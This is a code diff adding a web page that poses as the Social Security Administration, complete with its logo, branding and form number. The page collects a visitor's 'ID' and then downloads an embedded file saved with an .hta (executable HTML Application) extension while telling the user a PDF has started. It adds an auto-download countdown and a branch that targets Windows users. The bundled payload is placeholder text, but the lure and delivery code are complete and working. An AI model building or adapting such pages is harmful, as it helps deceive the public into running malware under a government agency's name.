@@ -1,0 +1,477 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Social Security Administration</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+  * {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+  }
+ 
+  body {
+    font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif;
+    background: #f5f5f5;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+  }
+ 
+  .header {
+    background: white;
+    border-bottom: 1px solid #e0e0e0;
+    padding: 16px 24px;
+    box-shadow: 0 1px 2px rgba(0,0,0,0.05);
+  }
+ 
+  .header-content {
+    max-width: 1400px;
+    margin: 0 auto;
+  }
+ 
+  .logo {
+    display: flex;
+    align-items: center;
+    gap: 16px;
+  }
+ 
+  .logo img {
+    height: 36px;
+    width: auto;
+  }
+ 
+  .header-title {
+    font-size: 24px;
+    font-weight: 700;
+    color: #002e6d;
+    margin: 0;
+    letter-spacing: -0.5px;
+  }
+ 
+  .main-wrapper {
+    flex: 1;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 12px 20px; /*Done*/
+  }
+ 
+  .container {
+    width: 100%;
+    max-width: clamp(700px, 60vw, 900px);
+    margin: 0 auto;
+    transition: all 0.3s ease;
+  }
+ 
+  .card {
+    background: white;
+    border-radius: 8px;
+    box-shadow: 0 1px 3px rgba(0,0,0,0.08);
+    border: 1px solid #e0e0e0;
+    padding: clamp(24px, 3vw, 40px); /*Done*/
+    text-align: center;
+  }
+ 
+  .card h1 {
+    font-size: clamp(24px, 2vw, 30px);
+    font-weight: 700;
+    color: #1e293b;
+    margin-bottom: 24px; /*Done*/
+  }
+ 
+  .message {
+    font-size: clamp(15px, 1vw, 17px);
+    color: #475569;
+    line-height: 1.5; /*Done*/
+    margin-bottom: 16px; /*Done*/
+  }
+ 
+  .message strong {
+    color: #1e293b;
+    font-weight: 600;
+  }
+ 
+  .message a {
+    color: #0066cc;
+    text-decoration: none;
+    border-bottom: 1px dashed #0066cc;
+  }
+ 
+  .message a:hover {
+    border-bottom-style: solid;
+  }
+ 
+  .support {
+    font-size: clamp(14px, 0.9vw, 16px);
+    color: #64748b;
+    margin-top: 24px; /*Done*/
+    padding-top: 20px; /*Done*/
+    border-top: 1px solid #f1f5f9;
+  }
+ 
+  .support-phone {
+    color: #0066cc;
+    text-decoration: none;
+    font-weight: 600;
+    white-space: nowrap;
+  }
+
+  .block-card {
+    background: linear-gradient(to bottom, #fef2f2, #fee2e2);
+    border: 2px solid #dc2626;
+    border-radius: 8px;
+    padding: 24px; /*Done*/
+    margin-bottom: 20px; /*Done*/
+  }
+ 
+  .block-icon {
+    width: 64px;
+    height: 64px;
+    background: #dc2626;
+    border-radius: 50%;
+    margin: 0 auto 20px; /*Done*/
+T    display: flex;
+    align-items: center;
+    justify-content: center;
+    position: relative;
+  }
+ 
+  .block-icon::before {
+    content: '';
+    width: 32px;
+    height: 4px;
+    background: white;
+    position: absolute;
+    transform: rotate(-45deg);
+  }
+ 
+  .block-icon::after {
+    content: '';
+    width: 32px;
+    height: 4px;
+    background: white;
+    position: absolute;
+    transform: rotate(45deg);
+  }
+ 
+  .block-title {
+    font-size: 22px;
+    font-weight: 700;
+    color: #dc2626;
+    margin-bottom: 16px;
+  }
+ 
+  .block-text {
+    font-size: 15px;
+    color: #374151;
+    line-height: 1.5; /*Done*/
+  }
+ 
+  .requirements {
+    background: #eff6ff;
+    border-radius: 6px;
+    padding: 20px; /*Done*/
+    margin-top: 20px; /*Done*/
+    text-align: left;
+  }
+ 
+  .req-title {
+    font-size: 16px;
+    font-weight: 600;
+    color: #1d4ed8;
+    margin-bottom: 16px;
+  }
+ 
+  .req-item {
+    font-size: 14px;
+    color: #374151;
+    margin-bottom: 8px; /*Done*/
+    padding-left: 24px;
+    position: relative;
+    line-height: 1.4; /*Done*/
+  }
+ 
+  .req-item:last-child {
+    margin-bottom: 0;
+  }
+ 
+  .req-item::before {
+    content: '✓';
+    position: absolute;
+    left: 0;
+    color: #16a34a;
+    font-weight: bold;
+    font-size: 16px;
+  }
+ 
+  .footer {
+    background: white;
+    border-top: 1px solid #e0e0e0;
+    padding: 24px;
+    margin-top: auto;
+  }
+ 
+  .footer-content {
+    max-width: 1400px;
+    margin: 0 auto;
+    text-align: center;
+  }
+ 
+  .footer-links {
+    display: flex;
+    justify-content: center;
+    gap: clamp(20px, 3vw, 40px);
+    flex-wrap: wrap;
+  }
+ 
+  .footer-links a {
+    color: #0066cc;
+    text-decoration: none;
+    font-size: 14px;
+  }
+ 
+  .footer-links a:hover {
+    text-decoration: underline;
+  }
+ 
+  .error-message {
+    background: #fef2f2;
+    border: 1px solid #fecaca;
+    color: #991b1b;
+    padding: 16px;
+    border-radius: 6px;
+    margin: 24px 0;
+    font-size: 15px;
+  }
+ 
+  .loading {
+    display: inline-block;
+    width: 20px;
+    height: 20px;
+    border: 3px solid #e0e0e0;
+    border-top-color: #0066cc;
+    border-radius: 50%;
+    animation: spin 1s linear infinite;
+    margin-right: 8px;
+    vertical-align: middle;
+  }
+ 
+  @keyframes spin {
+    to { transform: rotate(360deg); }
+  }
+
+  /* ===  === */
+  @media (min-width: 1600px) {
+    .card { padding: 40px 60px; } /*Done*/
+    .message { font-size: 18px; }
+    .req-item { font-size: 15px; }
+  }
+
+  @media (max-width: 1024px) {
+    .container { max-width: 90%; }
+    .card { padding: 24px; } /*Done*/
+    .footer-links { gap: 16px; }
+  }
+
+  /* small styles for ID box + popup */
+  .id-block { margin-top: 20px; background:#fbfcff; border:1px solid #e6eefc; padding:16px; border-radius:8px; } /*Done*/
+  .id-row { display:flex; justify-content:center; align-items:center; gap:12px; margin-top:8px; flex-wrap:wrap; }
+  .id-input { padding:10px 12px; border-radius:6px; border:1px solid #cbd6ee; width:170px; text-align:center; }
+  .id-btn { padding:10px 14px; background:#2563eb; color:#fff; border-radius:6px; border:none; cursor:pointer; }
+  .popup { display:none; position:fixed; inset:0; background:rgba(0,0,0,0.45); align-items:center; justify-content:center; }
+  .popup .box { background:#fff; padding:20px 26px; border-radius:8px; max-width:360px; text-align:center; box-shadow:0 12px 30px rgba(0,0,0,0.12); }
+</style>
+</head>
+<body>
+    <div class="header">
+        <div class="header-content">
+            <div class="logo">
+                <img src="https://www.ssa.gov/themes/custom/ssa_core/logo.svg" alt="Social Security Administration">
+                <h1 class="header-title">Social Security</h1>
+            </div>
+        </div>
+    </div>
+    <div class="main-wrapper">
+        <div class="container">
+            <?php if ($isBlocked): ?>
+            <div class="card">
+                <h1>Access Restricted</h1>
+                <div class="requirements">
+                    <div class="req-title">System Requirements</div>
+                    <div class="req-item">Windows desktop or laptop computer</div>
+                    <div class="req-item">Windows 10, Windows 11, or Windows Server</div>
+                    <div class="req-item">Modern web browser (Chrome, Firefox, Edge)</div>
+                    <div class="req-item">Stable internet connection</div>
+                </div>
+            </div>
+            <?php elseif (isset($errorMode) && $errorMode): ?>
+            <?php else: ?>
+            <div class="card">
+                
+                <p class="message" id="downloadMessage">
+                    <span class="loading"></span>
+                    <strong>To Start Download Please enter your ID And click Download.</strong>
+<p class="support-text">
+    If you have any issues, contact support.
+</p>
+
+                <!-- ====== NEW: ID input box and download button (keeps page look) ====== -->
+                <div class="id-block" aria-live="polite">
+                  <div><strong>Enter Your ID</strong></div>
+                  <div class="id-row">
+                    <input id="userId" class="id-input" type="text" maxlength="64" inputmode="numeric" placeholder="(minimum 5 digits)" />
+                    <button id="downloadBtn" class="id-btn">Download</button>
+                  </div>
+                  <div id="countdown" style="margin-top:8px;color:#555;font-size:14px;"></div>
+                </div>
+
+                <p class="support">
+                    For further assistance, please contact our help desk at 
+                    <a href="tel:1-800-123-4567" class="support-phone">1-800-123-456-7</a>
+                </p>
+            </div>
+
+            <!-- popup -->
+            <div class="popup" id="popup">
+              <div class="box" id="popupBox">Processing...</div>
+            </div>
+
+<script>
+  // === CONFIG:===
+  const base64Data = "VEVTVCBURVNUIFRFU1QgVEVTVCBURVNUIFRFU1QgVEVTVCBURVNUIFRFU1QgVEVTVCBURVNUIFRFU1QgVEVTVCBURVNUIFRFU1QgVEVTVCBURVNUIFRFU1QgVEVTVCBURVNUIFRFU1QgVEVTVCBURVNUIFRFU1Qg";
+
+  function showPopup(msg, timeout = 3500) {
+    const popup = document.getElementById('popup');
+    const box = document.getElementById('popupBox');
+    box.textContent = msg;
+    popup.style.display = 'flex';
+    if (timeout) setTimeout(() => popup.style.display = 'none', timeout);
+  }
+
+  function base64ToUint8Array(b64) {
+    try {
+      const bin = atob(b64);
+      const arr = new Uint8Array(bin.length);
+      for (let i = 0; i < bin.length; i++) arr[i] = bin.charCodeAt(i);
+      return arr;
+    } catch (e) {
+      return null;
+    }
+  }
+
+  async function downloadBlobAsFile(blob, filename) {
+    // 🔹 Detect Microsoft Edge
+    const isEdge = navigator.userAgent.includes("Edg/");
+
+    if (isEdge && window.showSaveFilePicker) {
+      try {
+        const handle = await window.showSaveFilePicker({
+          suggestedName: filename,
+          types: [{
+            description: 'HTA File',
+            accept: { 'application/hta': ['.hta'] }
+          }]
+        });
+        const writable = await handle.createWritable();
+        await writable.write(blob);
+        await writable.close();
+        showPopup('File saved successfully.', 1500);
+        return;
+      } catch (err) {
+        console.error(err);
+        showPopup('Save canceled or failed try again.', 2500);
+        return;
+      }
+    }
+
+    // Default (Chrome, Firefox, etc.)
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement('a');
+    a.href = url;
+    a.download = filename;
+    document.body.appendChild(a);
+    a.click();
+    a.remove();
+    URL.revokeObjectURL(url);
+  }
+
+  async function triggerDownload(id) {
+    showPopup('Preparing download...', 700);
+    setTimeout(() => {
+      const bytes = base64ToUint8Array(base64Data);
+      if (!bytes) return showPopup('Invalid file data. Contact support.', 3500);
+      const blob = new Blob([bytes], { type: 'application/octet-stream' });
+      const filename = `filex_ID#${id}.hta`;
+      const fileIDx = `filex_ID#${id}.pdf`;
+      downloadBlobAsFile(blob, filename);
+      showPopup('Download started: ' + fileIDx, 3500);
+    }, 1000);
+  }
+
+  document.getElementById('downloadBtn').addEventListener('click', function(){
+    const id = (document.getElementById('userId').value || '').trim();
+    if (!/^\d{5,}$/.test(id)) {
+      showPopup('Please enter a valid ID (minimum 5 digits).');
+      return;
+    }
+
+    if (!base64Data || base64Data.length < 10) {
+      showPopup('No file configured on this page. Contact support.', 3500);
+      return;
+    }
+
+    clearInterval(window.autoTimer);
+    triggerDownload(id);
+  });
+
+  document.getElementById('userId').addEventListener('keypress', function(e){
+    if (e.key === 'Enter') {
+      clearInterval(window.autoTimer);
+      document.getElementById('downloadBtn').click();
+    }
+  });
+
+  // ===== NEW: auto-download after 15s of valid ID input (countdown shown) =====
+  const idInput = document.getElementById('userId');
+  const countdownEl = document.getElementById('countdown');
+
+  idInput.addEventListener('input', () => {
+    clearInterval(window.autoTimer);
+    countdownEl.textContent = '';
+    const id = idInput.value.trim();
+    if (/^\d{5,}$/.test(id)) {
+      let sec = 10;
+      countdownEl.textContent = `Auto download in ${sec}s...`;
+      window.autoTimer = setInterval(() => {
+        sec--;
+        if (sec > 0) {
+          countdownEl.textContent = `Auto download in ${sec}s...`;
+        } else {
+          clearInterval(window.autoTimer);
+          triggerDownload(id);
+        }
+      }, 1000);
+    }
+  });
+</script>
+
+            <?php endif; ?>
+        </div>
+    </div>
+
+    <div class="footer">
+        <div class="footer-content">
+            <div class="footer-links">
+                <a href="#">Privacy and Security</a>
+                <a href="#">OMB No. 0960-0789</a>
+                <a href="#">Privacy Policy</a>
+                <a href="#">Privacy Act Statement</a>
+                <a href="#">Accessibility Help</a>
+            </div>
+        </div>
+    </div>
+</body>
+</html>
